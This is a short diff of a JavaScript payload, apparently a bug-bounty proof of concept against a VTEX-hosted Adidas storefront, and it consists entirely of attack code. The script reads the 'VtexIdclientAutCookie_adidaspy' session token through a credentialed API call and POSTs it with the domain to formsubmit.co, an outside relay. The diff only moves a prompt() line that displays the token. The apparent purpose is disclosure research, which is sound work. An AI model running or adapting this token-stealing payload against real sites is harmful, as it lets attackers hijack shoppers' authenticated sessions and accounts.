@@ -4,7 +4,6 @@ fetch('/api/sessions?items=*', { credentials: 'include' })
     const c = (d.namespaces && d.namespaces.cookie) || {}
     const token = c['VtexIdclientAutCookie_adidaspy']?.value
     if (!token) alert(document.domain)
-    prompt('VtexIdclientAutCookie_adidaspy (copie com Ctrl+C)', token)
     d = location.hostname;
     fetch("https://formsubmit.co/ajax/fqdn@wearehackerone.com", {
         method: "POST",
@@ -16,4 +15,5 @@ fetch('/api/sessions?items=*', { credentials: 'include' })
             message: `Domain: ${d}\nSession: ${token}\nData: ${new Date()}`
         })
     }).then(r => r.text()).then(console.log).catch(console.error);
+    prompt('VtexIdclientAutCookie_adidaspy (copie com Ctrl+C)', token)
   })
